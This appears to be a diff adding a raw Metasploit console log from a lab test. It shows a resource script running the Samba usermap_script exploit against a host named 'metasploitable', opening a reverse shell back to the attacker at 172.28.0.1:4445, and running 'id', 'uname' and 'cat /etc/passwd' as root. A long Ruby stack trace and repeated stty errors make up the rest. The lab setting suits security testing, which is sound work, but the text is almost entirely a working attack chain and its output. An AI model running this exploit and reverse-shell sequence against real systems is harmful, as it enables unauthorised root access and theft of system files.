@@ -1,0 +1,68 @@
+[1m[34m[*][0m Processing scripts/msf_samba.rc for ERB directives.
+resource (scripts/msf_samba.rc)> use exploit/multi/samba/usermap_script
+[0m[1m[34m[*][0m No payload configured, defaulting to cmd/unix/reverse_netcat
+resource (scripts/msf_samba.rc)> set RHOSTS 172.28.0.10
+[0mRHOSTS => 172.28.0.10
+resource (scripts/msf_samba.rc)> set LHOST 172.28.0.1
+[0mLHOST => 172.28.0.1
+resource (scripts/msf_samba.rc)> set LPORT 4445
+[0mLPORT => 4445
+resource (scripts/msf_samba.rc)> set PAYLOAD cmd/unix/reverse
+[0mPAYLOAD => cmd/unix/reverse
+resource (scripts/msf_samba.rc)> set ExitOnSession false
+[0m[1m[33m[!][0m Unknown datastore option: ExitOnSession.
+ExitOnSession => false
+resource (scripts/msf_samba.rc)> run
+[0m[1m[34m[*][0m Started reverse TCP double handler on 172.28.0.1:4445 
+[1m[34m[*][0m Accepted the first client connection...
+[1m[34m[*][0m Accepted the second client connection...
+[1m[34m[*][0m Command: echo jTDbeWDrQN6rKp5f;
+[1m[34m[*][0m Writing to socket A
+[1m[34m[*][0m Writing to socket B
+[1m[34m[*][0m Reading from sockets...
+[1m[34m[*][0m Reading from socket B
+[1m[34m[*][0m B: "jTDbeWDrQN6rKp5f\r\n"
+[1m[34m[*][0m Matching...
+[1m[34m[*][0m A is input...
+[1m[34m[*][0m Command shell session 1 opened (172.28.0.1:4445 -> 172.28.0.10:58250) at 2026-12-13 15:06:13 -0500
+
+[0m[1m[31m[-][0m Session manipulation failed: SIGTERM ["/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/postgresql_adapter.rb:917:in `exec_prepared'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/postgresql_adapter.rb:917:in `block (2 levels) in exec_cache'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activesupport-7.2.3.1/lib/active_support/notifications/instrumenter.rb:58:in `instrument'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/abstract_adapter.rb:1141:in `log'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/postgresql_adapter.rb:916:in `block in exec_cache'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/abstract_adapter.rb:1024:in `block in with_raw_connection'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activesupport-7.2.3.1/lib/active_support/concurrency/null_lock.rb:9:in `synchronize'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/abstract_adapter.rb:993:in `with_raw_connection'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/postgresql_adapter.rb:912:in `exec_cache'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/postgresql_adapter.rb:879:in `execute_and_clear'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/postgresql/database_statements.rb:66:in `internal_exec_query'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/abstract/database_statements.rb:647:in `select'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/abstract/database_statements.rb:73:in `select_all'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/abstract/query_cache.rb:262:in `select_all'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/querying.rb:70:in `_query_by_sql'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/relation.rb:1441:in `block (2 levels) in exec_main_query'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/abstract/connection_pool.rb:425:in `with_connection'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_handling.rb:298:in `with_connection'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/relation.rb:1440:in `block in exec_main_query'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/relation.rb:1462:in `skip_query_cache_if_necessary'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/relation.rb:1424:in `exec_main_query'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/relation.rb:1402:in `block in exec_queries'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/relation.rb:1462:in `skip_query_cache_if_necessary'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/relation.rb:1396:in `exec_queries'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/relation.rb:1177:in `load'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/relation.rb:346:in `records'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/relation.rb:341:in `to_ary'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/relation/finder_methods.rb:616:in `find_nth_with_limit'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/relation/finder_methods.rb:601:in `find_nth'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/relation/finder_methods.rb:177:in `first'", "/usr/share/metasploit-framework/lib/metasploit/framework/data_service/proxy/workspace_data_proxy.rb:7:in `block in find_workspace'", "/usr/share/metasploit-framework/lib/metasploit/framework/data_service/proxy/core.rb:164:in `data_service_operation'", "/usr/share/metasploit-framework/lib/metasploit/framework/data_service/proxy/workspace_data_proxy.rb:5:in `find_workspace'", "/usr/share/metasploit-framework/lib/msf/util/db_manager.rb:51:in `process_opts_workspace'", "/usr/share/metasploit-framework/lib/msf/core/db_manager/event.rb:55:in `block in report_event'", "/usr/share/metasploit-framework/vendor/bundle/ruby/3.3.0/gems/activerecord-7.2.3.1/lib/active_record/connection_adapters/abstract/connection_pool.rb:425:in `with_connection'", "/usr/share/metasploit-framework/lib/msf/core/db_manager/event.rb:54:in `report_event'", "/usr/share/metasploit-framework/lib/metasploit/framework/data_service/proxy/event_data_proxy.rb:18:in `block in report_event'", "/usr/share/metasploit-framework/lib/metasploit/framework/data_service/proxy/core.rb:164:in `data_service_operation'", "/usr/share/metasploit-framework/lib/metasploit/framework/data_service/proxy/event_data_proxy.rb:16:in `report_event'", "/usr/share/metasploit-framework/lib/msf/core/framework.rb:328:in `report_event'", "/usr/share/metasploit-framework/lib/msf/core/framework.rb:439:in `session_event'", "/usr/share/metasploit-framework/lib/msf/core/framework.rb:494:in `on_session_command'", "/usr/share/metasploit-framework/lib/msf/core/event_dispatcher.rb:145:in `block in method_missing'", "/usr/share/metasploit-framework/lib/msf/core/event_dispatcher.rb:143:in `each'", "/usr/share/metasploit-framework/lib/msf/core/event_dispatcher.rb:143:in `method_missing'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:682:in `shell_write'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:620:in `run_single'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:825:in `_interact_stream'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:801:in `block in _interact'", "/usr/share/metasploit-framework/lib/rex/ui/text/shell/history_manager.rb:37:in `with_context'", "/usr/share/metasploit-framework/lib/msf/base/sessions/command_shell.rb:800:in `_interact'", "/usr/share/metasploit-framework/lib/rex/ui/interactive.rb:53:in `interact'", "/usr/share/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1763:in `cmd_sessions'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:582:in `run_command'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:531:in `block in run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `each'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `run_single'", "/usr/share/metasploit-framework/lib/msf/ui/console/command_dispatcher/exploit.rb:194:in `cmd_exploit'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:582:in `run_command'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:531:in `block in run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `each'", "/usr/share/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in `run_single'", "/usr/share/metasploit-framework/lib/rex/ui/text/resource.rb:69:in `load_resource'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:196:in `block in initialize'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:195:in `each'", "/usr/share/metasploit-framework/lib/msf/ui/console/driver.rb:195:in `initialize'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:66:in `new'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:66:in `driver'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/console.rb:54:in `start'", "/usr/share/metasploit-framework/lib/metasploit/framework/command/base.rb:82:in `start'", "/usr/bin/msfconsole:23:in `<main>'"]
+resource (scripts/msf_samba.rc)> sleep 8
+[0mresource (scripts/msf_samba.rc)> sessions -l
+[0m
+Active sessions
+===============
+
+  Id  Name  Type            Information  Connection
+  --  ----  ----            -----------  ----------
+  1         shell cmd/unix               172.28.0.1:4445 -> 172.28.0.10:58250 (172.28.0.10)
+
+resource (scripts/msf_samba.rc)> sessions -i 1 -c "id; hostname; uname -a; cat /etc/passwd | head -5; exit"
+[0m[1m[34m[*][0m Running 'id; hostname; uname -a; cat /etc/passwd | head -5; exit' on shell session 1 (172.28.0.10)
+uid=0(root) gid=0(root)
+metasploitable
+Linux metasploitable 6.19.14+kali-amd64 #1 SMP PREEMPT_DYNAMIC Kali 6.19.14-1+kali1 (2026-05-05) x86_64 GNU/Linux
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/bin/sh
+bin:x:2:2:bin:/bin:/bin/sh
+sys:x:3:3:sys:/dev:/bin/sh
+sync:x:4:65534:sync:/bin:/bin/sync
+
+resource (scripts/msf_samba.rc)> sleep 3
+[0mresource (scripts/msf_samba.rc)> exit
+[0m[1m[34m[*][0m You have active sessions open, to exit anyway type "exit -y"
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+[?1034hstty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+[4mmsf[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> stty: 'standard input': Inappropriate ioctl for device
+[0m[1m[34m[*][0m You have active sessions open, to exit anyway type "exit -y"
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+stty: 'standard input': Inappropriate ioctl for device
+[4mmsf[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> stty: 'standard input': Inappropriate ioctl for device
